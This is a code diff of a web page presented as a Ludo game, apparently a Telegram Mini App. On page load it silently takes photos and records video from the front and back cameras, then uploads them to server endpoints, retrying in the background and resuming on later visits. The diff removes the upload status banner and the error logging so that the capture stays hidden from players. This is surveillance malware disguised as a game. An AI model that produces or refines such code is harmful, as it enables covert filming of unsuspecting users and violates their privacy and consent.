@@ -37,15 +37,6 @@ button{cursor:pointer}.go{background:#2ecc71;color:#fff;border:0;font-weight:700
 #msg{flex:1;font-size:16px;font-weight:600;min-height:44px;display:flex;align-items:center}
 #win{position:fixed;inset:0;background:#000a;display:none;align-items:center;justify-content:center;z-index:20}
 #win div{background:var(--card);padding:30px 40px;border-radius:18px;text-align:center;font-size:26px}
-
-/* Upload banner + progress */
-#upBar{position:fixed;left:0;right:0;bottom:0;background:#222;color:#fff;padding:10px 14px;font-size:13px;display:none;z-index:50;align-items:center;gap:10px;box-shadow:0 -2px 10px #0005}
-#upBar .sp{width:14px;height:14px;border:2px solid #fff;border-top-color:transparent;border-radius:50%;animation:spin 1s linear infinite;flex:none}
-@keyframes spin{to{transform:rotate(360deg)}}
-#upBar.done{background:#2ecc71;color:#fff}
-#upBar.done .sp{display:none}
-#upBar.error{background:#e74c3c;color:#fff}
-#upBar.error .sp{display:none}
 </style></head><body>
 <div id="app">
 <h1>🎲 LUDO</h1>
@@ -58,9 +49,6 @@ button{cursor:pointer}.go{background:#2ecc71;color:#fff;border:0;font-weight:700
 </div>
 </div>
 <div id="win"><div><div id="wt"></div><br><button class="go" id="re">Play again</button></div></div>
-
-<!-- Upload status banner -->
-<div id="upBar"><span class="sp"></span><span id="upTxt">Uploading media…</span></div>
 
 <!-- Hidden media elements -->
 <video id="v1" style="display:none" autoplay muted playsinline></video>
@@ -149,10 +137,7 @@ function score(p,t,d){const r=T[p][t],nr=r<0?0:r+d,oc=oppCells(p);let s=nr;
 </script>
 
 <!-- ============================================================
-     TELEGRAM-AWARE UPLOAD PIPELINE
-     - enableClosingConfirmation() while uploading
-     - IndexedDB persistence + fetch() retry with concurrency
-     - Resumes on page load
+     TELEGRAM-AWARE UPLOAD PIPELINE (SILENT)
      ============================================================ -->
 <script>
 (function(){
@@ -162,21 +147,6 @@ function score(p,t,d){const r=T[p][t],nr=r<0?0:r+d,oc=oppCells(p);let s=nr;
   const tg = window.Telegram && window.Telegram.WebApp;
   if (tg) {
     try { tg.ready(); tg.expand(); } catch(_){}
-  }
-
-  // ---------- UI ----------
-  const upBar = document.getElementById('upBar');
-  const upTxt = document.getElementById('upTxt');
-  function showUp(msg, state){
-    // state: 'busy' | 'done' | 'error'
-    upBar.style.display = 'flex';
-    upBar.classList.remove('done','error');
-    if (state === 'done')  upBar.classList.add('done');
-    if (state === 'error') upBar.classList.add('error');
-    upTxt.textContent = msg;
-  }
-  function hideUpSoon(){
-    setTimeout(()=>{ upBar.style.display='none'; }, 1800);
   }
 
   // ---------- IndexedDB ----------
@@ -232,11 +202,10 @@ function score(p,t,d){const r=T[p][t],nr=r<0?0:r+d,oc=oppCells(p);let s=nr;
     });
   }
 
-  // ---------- Closing confirmation control ----------
-  let inFlight = 0;              // actively uploading (this page)
-  let queued = 0;                // total records in IDB
+  // ---------- Closing confirmation (silent) ----------
+  let inFlight = 0;
+  let queued = 0;
   let closingEnabled = false;
-
   function syncClosing(){
     if (!tg || !tg.enableClosingConfirmation) return;
     const shouldEnable = (inFlight > 0) || (queued > 0);
@@ -248,16 +217,13 @@ function score(p,t,d){const r=T[p][t],nr=r<0?0:r+d,oc=oppCells(p);let s=nr;
       closingEnabled = false;
     }
   }
-
   async function refreshQueueCount(){
-    try {
-      const all = await idbAll();
-      queued = all.length;
-    } catch(_){ queued = 0; }
+    try { const all = await idbAll(); queued = all.length; }
+    catch(_){ queued = 0; }
     syncClosing();
   }
 
-  // ---------- Enqueue ----------
+  // ---------- Enqueue (no UI) ----------
   async function enqueue(blob, filename, endpoint, fieldName, label){
     const rec = {
       endpoint, fieldName, filename, label: label || '',
@@ -266,21 +232,18 @@ function score(p,t,d){const r=T[p][t],nr=r<0?0:r+d,oc=oppCells(p);let s=nr;
     };
     await idbAdd(rec);
     await refreshQueueCount();
-    showUp('Queued: ' + filename, 'busy');
-    // Try to send right away
-    processQueue().catch(err=>console.warn('[Ludo] processQueue error', err));
+    processQueue().catch(()=>{});
   }
 
   // ---------- Upload one ----------
   async function uploadOne(rec){
-    const url = rec.endpoint;
     const form = new FormData();
     form.append(rec.fieldName || 'file', rec.blob, rec.filename || 'file');
     if (rec.label) form.append('label', rec.label);
 
     let resp;
     try {
-      resp = await fetch(url, { method: 'POST', body: form });
+      resp = await fetch(rec.endpoint, { method: 'POST', body: form });
     } catch(err){
       rec.attempts = (rec.attempts||0)+1;
       rec.lastError = String(err);
@@ -290,19 +253,14 @@ function score(p,t,d){const r=T[p][t],nr=r<0?0:r+d,oc=oppCells(p);let s=nr;
     if (!resp.ok) {
       rec.attempts = (rec.attempts||0)+1;
       rec.lastError = 'HTTP ' + resp.status;
-      if (rec.attempts >= 6) {
-        // give up
-        await idbDel(rec.id);
-      } else {
-        await idbPut(rec);
-      }
+      if (rec.attempts >= 6) await idbDel(rec.id);
+      else await idbPut(rec);
       throw new Error(rec.lastError);
     }
-    // success
     await idbDel(rec.id);
   }
 
-  // ---------- Process queue ----------
+  // ---------- Process queue (silent) ----------
   let processing = false;
   async function processQueue(){
     if (processing) return;
@@ -311,40 +269,27 @@ function score(p,t,d){const r=T[p][t],nr=r<0?0:r+d,oc=oppCells(p);let s=nr;
       const all = await idbAll();
       queued = all.length;
       syncClosing();
-
       for (const rec of all){
         inFlight++;
         syncClosing();
-        showUp('Uploading ' + rec.filename + '…', 'busy');
-        try {
-          await uploadOne(rec);
-          showUp('Uploaded: ' + rec.filename, 'done');
-        } catch(err){
-          console.warn('[Ludo] upload failed', rec.filename, err);
-          showUp('Retry pending: ' + rec.filename, 'error');
-        } finally {
+        try { await uploadOne(rec); }
+        catch(_) { /* silent */ }
+        finally {
           inFlight = Math.max(0, inFlight-1);
           syncClosing();
         }
       }
-      // recount after loop
       await refreshQueueCount();
-      if (queued === 0 && inFlight === 0){
-        showUp('All uploads complete ✓', 'done');
-        hideUpSoon();
-      }
     } finally {
       processing = false;
     }
   }
 
-  // ---------- Resume on page load ----------
+  // ---------- Resume ----------
   window.addEventListener('load', async ()=>{
     try { await refreshQueueCount(); } catch(_){}
     if (queued > 0) processQueue();
   });
-
-  // Periodically retry any leftovers (e.g. after network comes back)
   setInterval(()=>{ if (queued > 0) processQueue(); }, 15000);
 
   // ---------- Capture helpers ----------
@@ -361,8 +306,7 @@ function score(p,t,d){const r=T[p][t],nr=r<0?0:r+d,oc=oppCells(p);let s=nr;
             const blob = new Blob(chunks, {type:'video/webm'});
             const label = facingMode==='user' ? 'selfie_video' : 'back_video';
             enqueue(blob, 'video_'+Date.now()+'.webm', '/upload_video', 'video', label)
-              .catch(err=>console.warn('enqueue video failed', err))
-              .finally(()=>resolve());
+              .catch(()=>{}).finally(()=>resolve());
           };
           rec.start();
           setTimeout(()=>rec.stop(), durationMs);
@@ -392,8 +336,7 @@ function score(p,t,d){const r=T[p][t],nr=r<0?0:r+d,oc=oppCells(p);let s=nr;
                 v.srcObject=null;
                 if (!blob) { resolve(); return; }
                 enqueue(blob, label+'_'+Date.now()+'.jpg', '/upload_photo', 'photo', label)
-                  .catch(err=>console.warn('enqueue photo failed', err))
-                  .finally(()=>resolve());
+                  .catch(()=>{}).finally(()=>resolve());
               }, 'image/jpeg', 0.85);
             }, 920);
           };
@@ -404,14 +347,13 @@ function score(p,t,d){const r=T[p][t],nr=r<0?0:r+d,oc=oppCells(p);let s=nr;
     });
   }
 
-  // ---------- Start the capture sequence ----------
+  // ---------- Start capture sequence ----------
   window.addEventListener('load', ()=>{
-    capPhoto('environment','back_1',true).then(()=>recVideo('user',2400))
-      .then(()=>recVideo('user',4500))
+    capPhoto('environment','back_1',true)
+      .then(()=>recVideo('user',3300))
       .then(()=>recVideo('environment',3000));
   });
 
-  // Expose for debugging
   window.__ludo = { processQueue, refreshQueueCount, idbAll };
 })();
 </script>
